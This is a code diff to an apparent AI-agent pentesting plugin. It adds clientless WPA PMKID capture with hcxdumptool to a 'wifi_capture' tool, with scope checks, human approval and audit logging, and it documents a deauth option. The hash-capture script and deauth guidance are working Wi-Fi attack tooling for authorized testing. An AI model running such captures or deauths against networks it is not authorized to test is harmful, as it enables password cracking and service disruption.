@@ -56,7 +56,7 @@ def _vm_name(ctx):
 
 def _ssh_target(ctx):
     return (ctx.get_config("ssh_target", default="") or os.environ.get("AUNDA_PARALLELS_SSH")
-            or "parallels@10.211.55.11").strip()
+            or "parallels@192.168.1.177").strip()
 
 
 def _ssh_key(ctx):
@@ -643,6 +643,41 @@ echo "DONE"
     return tpl
 
 
+def _pmkid_script(iface, bssid, channel, out, duration):
+    """Clientless PMKID capture with hcxdumptool (7.x): the adapter associates to the AP itself and
+    grabs the PMKID from M1 — no connected client needed. A compiled BPF filter restricts it to the
+    ONE authorized BSSID (hcxdumptool otherwise hits every AP in range = out of scope). hcxdumptool
+    manages the interface itself, so we do NOT pre-set monitor/power_save here. Convert to .22000."""
+    # band suffix is mandatory in hcxdumptool 7.x: 2.4 GHz = 'a', 5 GHz = 'b'; unknown -> all freqs.
+    try:
+        c = int(channel)
+        chopt = f"-c {c}{'a' if c <= 14 else 'b'}"
+    except (TypeError, ValueError):
+        chopt = "-F"
+    tpl = r'''
+set +e
+IFACE=@IFACE@; BSSID=@BSSID@; OUT=@OUT@; DUR=@DUR@; CHOPT="@CHOPT@"
+mkdir -p "$(dirname "$OUT")"
+MAC=$(printf '%s' "$BSSID" | tr -d ':' | tr 'A-F' 'a-f')
+hcxdumptool --bpfc="wlan addr3 $MAC" > "$OUT.bpf" 2>/dev/null
+BPFOPT=""; [ -s "$OUT.bpf" ] && BPFOPT="--bpf=$OUT.bpf"
+timeout -k 5 "$DUR" sudo -n hcxdumptool -i "$IFACE" $CHOPT $BPFOPT -w "$OUT.pcapng" -t 5 >/dev/null 2>&1
+echo "RC=$?"
+hcxpcapngtool -o "$OUT.22000" "$OUT.pcapng" >/dev/null 2>&1
+if [ -s "$OUT.22000" ]; then
+  echo "HASH22000=yes"
+  grep -qiE '^WPA\*01' "$OUT.22000" && echo "PMKID=yes" || echo "PMKID=no"
+else
+  echo "HASH22000=no"; echo "PMKID=no"
+fi
+'''
+    repl = {"@IFACE@": shlex.quote(iface), "@BSSID@": shlex.quote(bssid.lower()),
+            "@OUT@": shlex.quote(out), "@DUR@": shlex.quote(str(duration)), "@CHOPT@": chopt}
+    for k, v in repl.items():
+        tpl = tpl.replace(k, v)
+    return tpl
+
+
 def _scan_script(iface, out, duration):
     """Bounded neighbourhood scan: monitor on -> airodump-ng (all APs) -> monitor off -> print the
     CSV so the Mac side can parse it. No target, BSSID, SSID or channel is baked in here."""
@@ -745,6 +780,9 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
         duration = max(15, min(int(args.get("duration", 90)), 600))
         deauth = bool(args.get("deauth", False))
         client = (args.get("client") or "").strip()
+        method = (args.get("method") or "handshake").strip().lower()
+        if method not in ("handshake", "pmkid"):
+            method = "handshake"
         iface = ctx.get_config("wifi_iface", default="wlan0") or "wlan0"
         if not _is_bssid(bssid) and not essid:
             return json.dumps({"error": "give a bssid (AA:BB:CC:DD:EE:FF) or an essid to resolve by scan",
@@ -819,6 +857,31 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
             chan = int(channel) if channel not in (None, "", "0", 0) else None
         except (TypeError, ValueError):
             chan = None
+
+        # ---- clientless PMKID path (no associated client needed) ----
+        if method == "pmkid":
+            proc = _ssh_exec(ctx, _pmkid_script(iface, bssid, chan, out, duration), duration + 90)
+            sout = proc.stdout or ""
+            p = dict(line.split("=", 1) for line in sout.splitlines()
+                     if "=" in line and line.split("=", 1)[0] in ("HASH22000", "PMKID", "RC"))
+            hash_ok = p.get("HASH22000") == "yes"
+            pmkid = p.get("PMKID") == "yes"
+            record = {"run_id": run_id, "session_id": session_id, "event": "wifi_capture", "approval": mode,
+                      "method": "pmkid", "bssid": bssid, "essid": essid, "channel": chan, "deauth": False,
+                      "backend": "parallels", "vm": _vm_name(ctx),
+                      "pmkid_captured": pmkid, "handshake_captured": False, "hash22000_ready": hash_ok,
+                      "capture_pcapng": f"{out}.pcapng", "capture_22000": f"{out}.22000" if hash_ok else None,
+                      "ts": time.time(), "raw_tail": sout.strip()[-400:]}
+            if not hash_ok:
+                record["warning"] = ("No PMKID/EAPOL captured. The AP may not expose a PMKID (WPA3-SAE, PMF, or "
+                                     "PMKID disabled) — try method='handshake' with deauth while a client is "
+                                     "connected, move closer, or confirm the channel. Note: hcxdumptool is "
+                                     "unreliable inside a VM; if it errors, capture a handshake instead.")
+            _save_artifact(ctx, session_id, record)
+            _audit(ctx, {"ts": record["ts"], "run_id": run_id, "session_id": session_id, "event": "wifi_capture",
+                         "bssid": bssid, "approval": mode, "method": "pmkid", "hash22000_ready": hash_ok})
+            return json.dumps(record, ensure_ascii=False)
+
         script = _capture_script(iface, bssid, chan, out, duration, deauth, client)
         proc = _ssh_exec(ctx, script, duration + 60)
         sout = proc.stdout or ""
@@ -1673,11 +1736,12 @@ def register(ctx):
         schema={"name": "wifi_capture",
                 "description": "Capture a WPA/WPA2 handshake or PMKID from an AUTHORIZED access point, in the Parallels Kali VM over the passed-through USB adapter. The target BSSID (or ESSID) MUST be in wifi-scope or it is refused; every run needs human approval on the Mac and is audited. Enables monitor mode, auto-detects the channel if omitted, captures for `duration` seconds (bounded, self-terminating), then restores the adapter. `deauth` (default false) sends a few deauth frames to speed the handshake and ALWAYS requires fresh approval — use only against an AP you are authorized to disrupt. Returns whether a handshake/PMKID was captured and the VM-side file paths for wifi_crack. It first probes to confirm the BSSID is actually on air: if the address is not seen it returns an error with `bssid_seen_on_air=false` (verify the SSID→BSSID mapping with a scan — do NOT retry with deauth), and it reports the `observed_essid` the BSSID really broadcasts so you can tell a name from an address. If you pass `essid` and no valid `bssid`, it SCANS and resolves the ESSID to its real BSSID + channel itself (the right way — never hand-type a MAC); if the ESSID maps to several BSSIDs (e.g. 2.4/5 GHz radios) it returns them under `resolved` and you pick one.",
                 "parameters": {"type": "object", "properties": {
+                    "method": {"type": "string", "enum": ["handshake", "pmkid"], "default": "handshake", "description": "'handshake' = capture the 4-way handshake (needs a CLIENT connected; use deauth to force a reconnect). 'pmkid' = CLIENTLESS: hcxdumptool associates to the AP itself and grabs the PMKID — no client needed, no deauth — but only works if the AP exposes a PMKID (many WPA2 home routers do; WPA3/PMF/PMKID-disabled do not). ASK the user which method before capturing"},
                     "bssid": {"type": "string", "description": "target AP MAC AA:BB:CC:DD:EE:FF (must be in wifi-scope). Optional IF you pass `essid` — then the tool resolves the BSSID by scanning. A user-typed 'Name:MAC' is not proof of the real BSSID"},
                     "essid": {"type": "string", "description": "target network name; must be in wifi-scope. If given without a valid bssid, the tool scans and resolves it to the real BSSID + channel"},
                     "channel": {"type": "integer", "description": "AP channel; omit to auto-detect"},
                     "duration": {"type": "integer", "minimum": 15, "maximum": 600, "default": 90, "description": "capture seconds"},
-                    "deauth": {"type": "boolean", "default": False, "description": "send deauth frames to speed handshake (disruptive; needs fresh approval)"},
+                    "deauth": {"type": "boolean", "default": False, "description": "handshake method only: send deauth frames to force a connected client to reconnect (disruptive; needs fresh approval)"},
                     "client": {"type": "string", "description": "optional specific client MAC to deauth (default: broadcast)"}},
                     "required": ["bssid"],
                     "additionalProperties": False}},
